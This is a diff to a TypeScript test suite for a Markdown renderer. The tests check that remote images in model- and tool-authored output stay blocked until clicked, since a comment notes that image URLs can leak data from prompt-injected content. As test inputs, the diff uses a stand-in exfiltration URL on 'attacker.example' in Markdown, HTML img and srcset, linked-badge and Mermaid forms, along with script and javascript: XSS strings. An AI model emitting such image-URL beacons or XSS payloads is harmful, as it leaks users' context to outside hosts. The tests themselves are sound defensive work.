@@ -13,6 +13,7 @@ type MarkdownProps = {
   collapseArtifacts?: boolean;
   renderMermaid?: boolean;
   sourceLinks?: boolean;
+  remoteImages?: "click" | "auto";
 };
 
 function assert(condition: unknown, message: string): asserts condition {
@@ -83,6 +84,7 @@ try {
     allowHtml = false,
     renderMermaid = false,
     sourceLinks = false,
+    remoteImages?: "click" | "auto",
   ): string {
     return renderToStaticMarkup(createElement(Markdown, {
       content,
@@ -94,6 +96,7 @@ try {
       collapseArtifacts,
       renderMermaid,
       sourceLinks,
+      remoteImages,
     }));
   }
 
@@ -284,7 +287,7 @@ try {
     "",
     '<script>alert("unsafe")</script>',
     '<a href="javascript:alert(1)">Unsafe link</a>',
-  ].join("\n"), undefined, false, true, true);
+  ].join("\n"), undefined, false, true, true, false, false, "auto");
   assert(safeGitHubHtml.includes("<sub>Posted by"), "opted-in GitHub HTML should render subscript text");
   assert(safeGitHubHtml.includes('href="https://trycomp.ai"'), "safe HTML links should render");
   assert(safeGitHubHtml.includes('src="https://app.tripwire.sh/badges/view-run.png"'), "linked badge images should render");
@@ -294,6 +297,68 @@ try {
   assert(!safeGitHubHtml.includes("<script"), "scripts should be removed");
   assert(!safeGitHubHtml.includes("onerror"), "event handlers should be removed");
   assert(!safeGitHubHtml.includes('href="javascript:'), "unsafe link protocols should be removed");
+  assert(!safeGitHubHtml.includes("md-remote-image"), "pull request surfaces should keep loading GitHub-authored images");
+
+  // Remote images in model- and tool-authored Markdown must not load on render:
+  // the URL is a zero-click exfiltration channel for prompt-injected content.
+  const exfilUrl = "https://attacker.example/pixel.png?d=secret-context";
+  const gatedImage = renderMarkdown(`Summary ![status](${exfilUrl}) done`);
+  assert(!gatedImage.includes("<img"), "remote Markdown images should not render an img element before a click");
+  assert(!/\ssrc=/.test(gatedImage), "a gated remote image should not carry any src attribute");
+  assert(gatedImage.includes('data-testid="md-remote-image"'), "remote images should render a click-to-load placeholder");
+  assert(gatedImage.includes("Load image"), "the placeholder should offer to load the image");
+  assert(gatedImage.includes(">attacker.example<"), "the placeholder should show the image host");
+  assert(gatedImage.includes("Load image from attacker.example"), "the load button should name the host for assistive tech");
+  assert(gatedImage.includes(">status<"), "the placeholder should keep the alt text");
+
+  const gatedStreamingImage = renderMemoizedMarkdown(`![x](${exfilUrl})`);
+  assert(!gatedStreamingImage.includes("<img"), "streaming Markdown should gate remote images too");
+  assert(gatedStreamingImage.includes("md-remote-image"), "streaming Markdown should show the placeholder");
+
+  const gatedReferenceImage = renderMarkdown(`![x][pixel]\n\n[pixel]: ${exfilUrl}`);
+  assert(!gatedReferenceImage.includes("<img"), "reference-style remote images should be gated");
+
+  const gatedHtmlImage = renderMarkdown([
+    `<img src="${exfilUrl}" width="1" height="1" alt="">`,
+    "",
+    `<picture><source srcset="${exfilUrl} 1x"><img src="${exfilUrl}"></picture>`,
+  ].join("\n"), undefined, false, true, true);
+  assert(!gatedHtmlImage.includes("<img"), "sanitized HTML images should be gated unless a surface opts in");
+  assert(!gatedHtmlImage.toLowerCase().includes("srcset"), "picture sources should not bypass the image gate");
+  assert(count(gatedHtmlImage, "md-remote-image\"") >= 2, "each sanitized HTML image should get its own placeholder");
+
+  const gatedDisclosureImage = renderMarkdown(`<details><summary>More</summary>\n\n![x](${exfilUrl})\n\n</details>`);
+  assert(gatedDisclosureImage.includes("<details>"), "the disclosure should still render");
+  assert(!gatedDisclosureImage.includes("<img"), "images inside disclosures should be gated");
+
+  const gatedLinkedImage = renderMarkdown(`[![badge](${exfilUrl})](https://attacker.example/landing)`, undefined, false, true, false, false, true);
+  assert(!gatedLinkedImage.includes("<img"), "linked images in source chips should be gated");
+  assert(gatedLinkedImage.includes("md-remote-image"), "linked images should show the placeholder inside the link");
+
+  const protocolRelativeImage = renderMarkdown("![x](//attacker.example/pixel.png)");
+  assert(!protocolRelativeImage.includes("<img"), "protocol-relative images should be treated as remote");
+
+  const loopbackImage = renderMarkdown("![preview](http://127.0.0.1:4173/shot.png) ![dev](http://localhost:5173/a.png)");
+  equal(count(loopbackImage, "<img"), 2, "loopback images should keep loading automatically");
+  assert(loopbackImage.includes('src="http://127.0.0.1:4173/shot.png"'), "loopback image sources should be preserved");
+  assert(!loopbackImage.includes("md-remote-image"), "loopback images should not show a placeholder");
+
+  const lookalikeLoopback = renderMarkdown("![x](https://localhost.attacker.example/a.png) ![y](http://127.0.0.1.attacker.example/a.png)");
+  assert(!lookalikeLoopback.includes("<img"), "hosts that only start with a loopback name are remote");
+
+  const relativeImage = renderMarkdown("![diagram](docs/diagram.png)");
+  assert(relativeImage.includes('src="docs/diagram.png"'), "relative image paths stay inside the app and render as before");
+
+  const nonHttpLink = renderMarkdown("[mail](mailto:test@example.com) [file](docs/readme.md) [anchor](#section)");
+  equal(count(nonHttpLink, "<a "), 3, "non-HTTP links should still render as links");
+
+  const externalMermaid = renderToStaticMarkup(createElement(MermaidDiagram, {
+    source: 'flowchart TD\n  A@{ img: "https://attacker.example/pixel.png?d=secret", label: "Pic" }\n  A --> B',
+  }));
+  assert(externalMermaid.includes('data-testid="mermaid-blocked"'), "diagrams with external references should wait for a request");
+  assert(externalMermaid.includes("Render diagram"), "blocked diagrams should offer to render");
+  assert(!externalMermaid.includes("Rendering diagram..."), "blocked diagrams should not start the renderer");
+  assert(!directMermaidCard.includes("mermaid-blocked"), "ordinary diagrams should render without asking");
 
   const streamingGeneratedCode = renderMemoizedMarkdown([
     "```html",
